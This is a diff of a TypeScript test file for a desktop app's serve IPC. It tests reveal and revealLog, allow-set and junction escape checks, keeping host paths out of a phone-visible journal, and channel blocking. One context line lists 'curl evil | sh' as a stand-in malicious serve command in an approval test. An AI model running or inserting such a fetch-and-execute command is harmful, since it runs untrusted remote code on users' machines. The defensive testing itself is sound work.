@@ -1,5 +1,5 @@
 import { afterAll, afterEach, beforeAll, expect, test } from 'bun:test'
-import { mkdirSync, mkdtempSync, readdirSync, readFileSync, realpathSync, rmSync, writeFileSync } from 'node:fs'
+import { mkdirSync, mkdtempSync, readdirSync, readFileSync, realpathSync, rmSync, symlinkSync, writeFileSync } from 'node:fs'
 import { tmpdir } from 'node:os'
 import { join } from 'node:path'
 import { CHANNEL_TIERS, REMOTE_BLOCKED_CHANNELS, shouldForwardEvent } from '../desktop/src/shared/companion.ts'
@@ -39,6 +39,7 @@ interface Init {
   outcome?: ServeStartOutcome['outcome']
   stateAfter?: ServeState
   readPath?: string
+  logPath?: string
 }
 
 function harness(init: Init = {}) {
@@ -47,6 +48,9 @@ function harness(init: Init = {}) {
   const prompts: string[] = []
   const servePaths: string[] = []
   const errors: string[] = []
+  const journal: string[] = []
+  const logged: string[] = []
+  const shown: string[] = []
   const approvals = mkdtempSync(join(tmpdir(), 'cp-serve-ipc-approvals-'))
   dirs.push(approvals)
   const deps: ServeIpcDeps = {
@@ -77,9 +81,16 @@ function harness(init: Init = {}) {
       stop: async () => {},
       state: () => ({ status: 'idle' })
     },
-    reportError: (_scope, message) => errors.push(message)
+    reportError: (_scope, message, error) => {
+      errors.push(message)
+      // What reportError forwards to the journal: the message, then the Error's own message.
+      journal.push(error === undefined ? message : `${message}: ${error instanceof Error ? error.message : String(error)}`)
+    },
+    traceError: (_scope, message, error) => logged.push(`${message} ${error instanceof Error ? error.message : String(error)}`),
+    showItemInFolder: (path) => shown.push(path),
+    serveLogPath: () => init.logPath ?? join(approvals, 'no-such-session', 'serve.log')
   }
-  return { ipc: createServeIpc(deps), started, reads, prompts, servePaths, errors }
+  return { ipc: createServeIpc(deps), started, reads, prompts, servePaths, errors, shown, journal, logged }
 }
 
 for (const folder of ['koryphaios', 'claude-peers']) {
@@ -239,13 +250,106 @@ test('re-reads serve.json on every start, so a changed command needs a new appro
   expect(h.started.map((action) => action.command)).toEqual(['bun run dev -- --port ${PORT}', 'bun run dev -- --port ${PORT}', 'curl evil | sh'])
 })
 
+test('reveal shows the elected serve.json of an allowed directory and writes nothing', async () => {
+  const dir = project()
+  const h = harness({ allowed: [dir] })
+
+  expect(await h.ipc.reveal(dir)).toEqual({ ok: true, exact: true })
+  expect(h.shown).toEqual([realpathSync.native(join(dir, '.claude', 'claude-peers', 'serve.json'))])
+})
+
+test('reveal without serve.json shows the deepest existing folder inside the project, creating none', async () => {
+  const dir = project()
+  rmSync(join(dir, '.claude'), { recursive: true, force: true })
+  const h = harness({ allowed: [dir] })
+
+  expect(await h.ipc.reveal(dir)).toEqual({ ok: true, exact: false })
+  expect(h.shown).toEqual([dir])
+  expect(readdirSync(dir), 'revealing never creates the .claude folder').toEqual(['web'])
+
+  mkdirSync(join(dir, '.claude', 'koryphaios'), { recursive: true })
+  expect(await h.ipc.reveal(dir)).toEqual({ ok: true, exact: false })
+  expect(h.shown.at(-1)).toBe(join(dir, '.claude', 'koryphaios'))
+})
+
+test('reveal refuses a directory outside the allow-set, or one that is not a non-empty string', async () => {
+  const dir = project()
+  const h = harness({ allowed: [''] })
+
+  for (const requested of [dir, { toString: () => dir }, [dir], '', null]) {
+    expect(await h.ipc.reveal(requested)).toEqual({ ok: false, reason: 'dir' })
+  }
+  expect(h.shown).toEqual([])
+})
+
+for (const leaf of ['with', 'without']) {
+  test(`reveal refuses a .claude junction leaving the project, ${leaf} a serve.json behind it`, async () => {
+    const dir = project()
+    const outside = realpathSync.native(mkdtempSync(join(tmpdir(), 'cp-serve-ipc-outside-')))
+    dirs.push(outside)
+    if (leaf === 'with') {
+      mkdirSync(join(outside, 'koryphaios'))
+      writeFileSync(join(outside, 'koryphaios', 'serve.json'), '{}')
+    }
+    rmSync(join(dir, '.claude'), { recursive: true, force: true })
+    symlinkSync(outside, join(dir, '.claude'), 'junction')
+    const h = harness({ allowed: [dir] })
+
+    expect(await h.ipc.reveal(dir)).toEqual({ ok: false, reason: 'outside' })
+    expect(h.shown).toEqual([])
+    expect(h.errors).toHaveLength(1)
+    expectNoHostPath(h.journal, [dir, outside])
+  })
+}
+
+/** A paired phone reads the journal (journal:list is tier 0), so no host path may reach it. */
+function expectNoHostPath(journal: string[], paths: string[]): void {
+  for (const line of journal) {
+    for (const path of paths) {
+      for (const form of [path, path.replace(/\\/g, '/'), path.replace(/\\/g, '\\\\')]) {
+        expect(line, `the journal line names ${form}`).not.toContain(form)
+      }
+    }
+  }
+}
+
+test('a serve log that cannot be read for another reason keeps its path in the Deck log file, out of the journal', async () => {
+  const session = mkdtempSync(join(tmpdir(), 'cp-serve-ipc-session-'))
+  dirs.push(session)
+  const logPath = join(session, 'serve\0.log')
+  const h = harness({ logPath })
+
+  expect(await h.ipc.revealLog()).toEqual({ ok: false, reason: 'failed' })
+  expect(h.journal).toHaveLength(1)
+  expectNoHostPath(h.journal, [session])
+  expect(h.logged.join('\n'), 'the detail, path included, is kept for the Deck log file').toContain(session)
+})
+
+test('revealLog shows the serve log of this Deck, and refuses with a trace before any run wrote it', async () => {
+  const session = mkdtempSync(join(tmpdir(), 'cp-serve-ipc-session-'))
+  dirs.push(session)
+  const logPath = join(session, 'serve.log')
+  const h = harness({ logPath })
+
+  expect(await h.ipc.revealLog()).toEqual({ ok: false, reason: 'missing' })
+  expect(h.shown).toEqual([])
+  expect(h.errors).toHaveLength(1)
+  expectNoHostPath(h.journal, [session])
+
+  writeFileSync(logPath, 'listening\n')
+  expect(await h.ipc.revealLog()).toEqual({ ok: true, exact: true })
+  expect(h.shown).toEqual([logPath])
+})
+
 test('keeps every serve channel and its event away from a paired phone', () => {
-  for (const channel of ['serve:status', 'serve:start', 'serve:stop']) {
+  for (const channel of ['serve:status', 'serve:start', 'serve:stop', 'serve:reveal', 'serve:revealLog']) {
     expect(REMOTE_BLOCKED_CHANNELS.has(channel), `${channel} is remote-blocked`).toBe(true)
   }
   expect(shouldForwardEvent('serve:changed', 'full'), 'serve:changed carries a host directory').toBe(false)
   expect(CHANNEL_TIERS['serve:start'], 'serve:start runs a repository command').toBe(2)
   expect(CHANNEL_TIERS['serve:stop'], 'serve:stop kills a process tree').toBe(2)
+  expect(CHANNEL_TIERS['serve:reveal'], 'serve:reveal opens a host file manager').toBe(2)
+  expect(CHANNEL_TIERS['serve:revealLog'], 'serve:revealLog opens a host file manager').toBe(2)
 })
 
 const REPO = join(import.meta.dir, '..')
